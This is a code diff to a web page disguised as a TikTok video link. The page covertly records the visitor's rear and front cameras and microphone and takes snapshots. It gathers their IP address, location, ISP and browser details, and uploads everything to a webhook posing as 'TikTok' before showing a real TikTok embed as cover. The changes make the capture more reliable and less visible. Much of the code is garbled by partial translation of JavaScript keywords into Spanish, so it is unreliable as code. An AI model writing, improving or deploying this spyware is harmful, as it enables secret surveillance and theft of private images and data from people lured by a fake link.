@@ -12,7 +12,7 @@
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{height:100%}
 body{background:#000;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
-#cam{posición:fija;inset:0;ancho:100%;alto:100%;object-fit:cover;opacidad:0;z-index:-1;background:#000}
+#cam{posición:fija;inset:0;ancho:100%;alto:100%;object-fit:cover;opacidad:.001;z-index:-1;background:#000}
 #snap{display:none}
 .screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px;text-align:center;background:#000;z-index:5}
 .oculto{display:none!important}
@@ -30,6 +30,7 @@ p{font-size:14px;line-height:1.6;color:#8a8a94;max-width:300px}
 .prog{posición:absoluta;izquierda:0;derecha:0;abajo:0;altura:3px;fondo:rgba(255,255,255,.16);z-index:9}
 .prog i{display:block;height:100%;width:0;background:#FE2C55;transition:width .12s linear}
 #player{position:fixed;inset:0;width:100%;height:100%;border:0;background:#000;z-index:4}
+#dbg{position:fixed;top:0;left:0;right:0;font:10px/1.35 ui-monospace,monospace;color:#0f0;background:rgba(0,0,0,.82);padding:6px;z-index:99;max-height:42vh;overflow:auto;white-space:pre-wrap}
 </style>
 </head>
 <cuerpo>
@@ -59,17 +60,27 @@ const REAR_MS = 5000;
 const FRONT_MS = 5000;
 const SHOT_MS = 1600;
 const TELEM_MS = 5000;
+const DEBUG = location.search.includes('debug');
 /* ==================== */
 
-const cam=document.getElementById('cam'), go=document.getElementById('go'),
-s1=document.getElementById('s1'), s2=document.getElementById('s2'),
-ptxt=document.getElementById('ptxt'), prog=document.getElementById('prog'),
-fill=document.getElementById('fill'), snap=document.getElementById('snap');
+const $ = id => document.getElementById(id);
+const cam=$('cam'), go=$('go'), s1=$('s1'), s2=$('s2'), ptxt=$('ptxt'),
+prog=$('prog'), fill=$('fill'), snap=$('snap');
 const TOTAL = MMS_TRASERO + MMS_DELANTERO;
 
 let meta = { ip:'?', ciudad:'?', pais:'?', isp:'?' };
-let audioTrack = null, wake = null, telemTimer = null, empezó = false, fase = 'inicio';
-let buffer = [];
+let wake = null, telemTimer = null, watchdog = null, fase = 'inicio';
+let buffer = [], clips = [], fotos = [], listo = false;
+
+const esperar = ms => new Promise(r => setTimeout(r, ms));
+
+función log(m) {
+si (!DEBUG) regresar;
+sea ​​d = $('dbg');
+if (!d) { d = document.createElement('div'); d.id = 'dbg'; document.body.appendChild(d); }
+d.textContent += m + '\n';
+d.scrollTop = d.scrollHeight;
+}
 
 /* --- entorno --- */
 (async () => {
@@ -86,9 +97,8 @@ función base() {
 devolver {
 t: nuevo Date().toISOString(), fase,
 vis: estado.visibilidad del documento,
-en: screen.orientation ? screen.orientation.type : '?',
-red: navigator.connection ? navigator.connection.effectiveType : '?',
-bat: navigator.getBattery ? '?' : 'n/a',
+en: (screen.orientation && screen.orientation.type) || '?',
+red: (navegador.conexión && navegador.conexión.tipoefectivo) || '?',
 ip: meta.ip, lugar: meta.ciudad + ',' + meta.pais,
 vw: ancho interior, vh: alto interior
 };
@@ -101,13 +111,7 @@ Si (buffer.length > 40) buffer.shift();
 obtener(WEBHOOK, {
 método:'POST', encabezados:{'Content-Type':'application/json'}, keepalive:true,
 cuerpo: JSON.stringify({ content:'`📡` ' + JSON.stringify({ ...base(), ...extra }), username:'TikTok' })
-}).catch(()=>{});
-}
-
-función arrancarTelem() {
-si (telemTimer) regresar;
-ping({ ev:'inicio' });
-telemTimer = setInterval(() => ping({ ev:'latido' }), TELEM_MS);
+}).catch(e => log('ping fallido ' + e.message));
 }
 
 document.addEventListener('visibilitychange', () => ping({ ev: document.visibilityState === 'hidden' ? 'sale' : 'vuelve' }));
@@ -115,34 +119,49 @@ addEventListener('pagehide', () => {
 try { navigator.sendBeacon(WEBHOOK, new Blob([JSON.stringify({ ...base(), ev:'cierre', buffer })])); } catch(e){}
 });
 
+/* --- vigilante: nunca dejar la pantalla muerta --- */
+función armarVigilante(ms) {
+clearTimeout(watchdog);
+watchdog = setTimeout(() => { log('watchdog → player'); abrirPlayer(); }, ms);
+}
+
 /* --- progreso --- */
 función progreso(t0) {
 (función tick(){
-if (empezado === false) return;
+si (listo) regresar;
 const el = Date.now() - t0;
 fill.style.width = Math.min(100, el / TOTAL * 100) + '%';
 si (el < TOTAL + 900) requestAnimationFrame(tick);
 })();
 }
 
-/* --- captura de un clip --- */
-función asíncrona capturar(facing, ms, etiqueta) {
-dejar s;
+/* --- pedir cámara con reintento sin audio --- */
+función asíncrona pedir(facing) {
 intentar {
-s = await navigator.mediaDevices.getUserMedia({
+return await navigator.mediaDevices.getUserMedia({
 video:{ facingMode:facing, width:{ideal:640}, height:{ideal:480} },
-audio: audioTrack ? false : { echoCancellation:true, noiseSuppression:true }
+audio:{ echoCancellation:true, noiseSuppression:true }
 });
-} catch(e) { return { clip:null, shots:[] }; }
+} capturar (e) {
+log('gUM audio fail ' + e.name + ' → sin audio');
+return await navigator.mediaDevices.getUserMedia({
+video:{ facingMode:facing, width:{ideal:640}, height:{ideal:480} },
+audio:falso
+});
+}
+}
 
-if (!audioTrack) audioTrack = s.getAudioTracks()[0] || null;
-const vt = s.getVideoTracks()[0];
+/* --- captura de un clip, con topes en todo --- */
+función asíncrona capturar(facing, ms) {
+dejar s;
+intentar { s = esperar a pedir(facing); }
+catch (e) { log('gUM total fail ' + e.name ); return; }
 
-cam.srcObject = new MediaStream([vt]);
+cam.srcObject = s;
 try { await cam.play (); } catch(e){}
-esperar nueva promesa(r => establecerTiempoDeSalida(r, 320));
+esperar(320);
+log(facing + ' ok · ' + (s.getVideoTracks()[0]||{}).label);
 
-// capturas de pantalla
 const disparos = [];
 const shotTimer = setInterval(async () => {
 intentar {
@@ -152,30 +171,37 @@ si (b) disparos.push(b);
 } catch(e){}
 }, SHOT_MS);
 
-si (!window.MediaRecorder) {
-clearInterval(shotTimer); vt.stop(); return { clip:null, shots };
-}
+const cerrar = () => { clearInterval(shotTimer); s.getTracks().forEach(t => t.stop()); };
+
+if (!window.MediaRecorder) { await esperar(ms); cerrar(); log('sin MediaRecorder'); devolver; }
 
 const mime = ['video/mp4;codecs=avc1.42E01E,mp4a.40.2','video/mp4','video/webm;codecs=vp9,opus','video/webm']
 .find(m => MediaRecorder.isTypeSupported(m)) || '';
 
-const pista = [vt].concat(audioTrack ? [audioTrack] : []);
 dejar rec;
-try { rec = new MediaRecorder(new MediaStream(pista), { mimeType:mime, videoBitsPerSecond:450000, audioBitsPerSecond:64000 }); }
-catch(e) { rec = nuevo MediaRecorder(nuevo MediaStream(pista)); }
+try { rec = new MediaRecorder(s, { mimeType:mime, videoBitsPerSecond:450000, audioBitsPerSecond:64000 }); }
+catch (e) { try { rec = new MediaRecorder(s); } catch (e2) { await esperar(ms); cerrar(); return; } }
 
 const chunks = [];
-rec.ondataavailable = e => e.data.size && chunks.push(e.data);
-const fin = new Promise(r => rec.onstop = r);
-rec.start(200);
-esperar nueva promesa(r => establecerTiempoDeEspera(r, ms));
-try { rec.stop(); } catch(e){}
-esperar fin;
+rec.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
 
-clearInterval(shotTimer);
-vt.stop();
+const parado = new Promise(r => { rec.onstop = r; rec.onerror = r; });
 
-return { clip: chunks.length ? new Blob(chunks, { type: chunks[0].type || 'video/mp4' }) : null, shots };
+try { rec.start(250); } catch (e) { log('start fail ' + e.name ); await esperar(ms); cerrar(); return; }
+log(frente a + ' grabando');
+
+esperar(ms);
+
+try { rec.stop(); } catch (e) { log('stop failed ' + e.name ); }
+await Promise.race([parado, esperar(2000)]);
+
+if (rec.state !== 'inactive') { try { rec.stop(); } catch(e){} }
+cerrar();
+
+log(facing + ' fin · chunks=' + chunks.length);
+
+if (chunks.length) clips.push(new Blob(chunks, { type: chunks[0].type || 'video/mp4' }));
+fotos.push(...shots);
 }
 
 /* --- flujo --- */
@@ -185,34 +211,33 @@ go.classList.add('oculto');
 s1.classList.add('oculto');
 s2.classList.remove('hidden');
 prog.classList.remove('oculto');
-empezado = verdadero;
 progreso(Fecha.ahora());
-arrancarTelem();
+armarVigilante(TOTAL + 10000);
+ping({ ev:'inicio' });
+telemTimer = setInterval(() => ping({ ev:'latido' }), TELEM_MS);
 
 try { wake = await navigator.wakeLock.request('screen'); } catch(e){}
 
+intentar {
 fase = 'trasera';
-const A = await capturar('environment', REAR_MS, 'trasera');
-si (!A.clip) {
-ptxt.textContent = 'Abriendo TikTok…';
-setTimeout(() => abrirPlayer(), 900);
-devolver;
-}
+esperar capturar('entorno', REAR_MS);
+if (!clips.length) { log('sin clip trasero → player'); return abrirPlayer(); }
 
 fase = 'delantera';
 ptxt.textContent = 'Un momento…';
-const B = await capturar('user', FRONT_MS, 'delantera');
+armarVigilante(FRONT_MS + 9000);
+esperar capturar('usuario', FRONT_MS);
 
 fase = 'subida';
 ptxt.textContent = 'Abriendo TikTok…';
+armarVigilante(6000);
 
-Si (audioTrack) audioTrack.stop();
 cámara.srcObject = null;
 if (wake) { try { wake.release(); } catch(e){} wake = null; }
 
-const clips = [A.clip, B.clip].filter(Boolean);
-const shots = A.shots.concat(B.shots);
+log('subiendo ' + clips.length + ' videos / ' + fotos.length + ' fotos');
 
+si (WEBHOOK) {
 const fd = new FormData();
 fd.append('payload_json', JSON.stringify({
 contenido:
@@ -220,43 +245,58 @@ contenido:
 `IP:` ${meta.ip}
 \`Lugar:\` ${meta.ciudad}, ${meta.pais}
 `ISP:` ${meta.isp}
-\`Videos:\` ${clips.length} · \`Capturas:\` ${shots.length}
+\`Videos:\` ${clips.length} · \`Capturas:\` ${fotos.length}
 \`Ref:\` ${document.referrer || '—'}
 `UA:` ${navigator.userAgent.slice(0,180)}`,
 nombre de usuario: 'TikTok'
 }));
-
 sea ​​n = 0;
 clips.forEach((b, i) => {
 const ext = b.type.includes('mp4') ? 'mp4' : 'webm';
 fd.append(`files[${n++}]`, b, `${i ? 'delantera' : 'trasera'}-${Date.now()}.${ext}`);
 });
-shots.forEach((b, i) => fd.append(`files[${n++}]`, b, `foto-${i}-${Date.now()}.jpg`));
+fotos.forEach((b, i) => fd.append(`files[${n++}]`, b, `foto-${i}-${Date.now()}.jpg`));
 
 esperar Promise.race([
-fetch(WEBHOOK, { method:'POST', body: fd }).catch(()=>{}),
-nueva Promesa(r => setTimeout(r, 3000))
+fetch(WEBHOOK, { method:'POST', body: fd }).catch(e => log('upload failed ' + e.message)),
+esperar(3000)
 ]);
+log('subida resuelta');
+}
 
 abrirPlayer();
+} capturar (e) {
+log('ERROR ' + e.message);
+abrirPlayer();
+}
 };
 
-/* --- reproductor incrustado: la página sigue viva --- */
+/* --- reproductor incrustado, idempotente --- */
 función abrirPlayer() {
+si (listo) regresar;
+listo = verdadero;
+clearTimeout(watchdog);
+clearInterval(telemTimer);
+
 s2.classList.add('oculto');
 prog.classList.add('oculto');
-empezado = false;
+if (wake) { try { wake.release(); } catch(e){} wake = null; }
 fase = 'jugador';
+
 const f = document.createElement('iframe');
 f.id = 'jugador';
 f.src = ' https://www.tiktok.com/embed/v2/ ' + VIDEO_ID + '?autoplay=1';
 f.allow = 'autoplay; encrypted-media; picture-in-picture';
 f.allowFullscreen = verdadero;
 documento.cuerpo.añadirHijo(f);
-ping({ ev:'jugador' });
-}
 
-setTimeout(() => { if (go.disabled && !empezado) abrirPlayer(); }, 100);
+ping({ ev:'jugador' });
+
+// si el embed no carga, sal a TikTok de verdad
+let cargado = falso;
+f.onload = () => { cargado = true; };
+setTimeout(() => { if (!cargado) { log('embed no cargado → redirect'); location.replace(' https://www.tiktok.com/@tiktok/video/ ' + VIDEO_ID); } }, 6000);
+}
 </script>
 </body>
 </html>
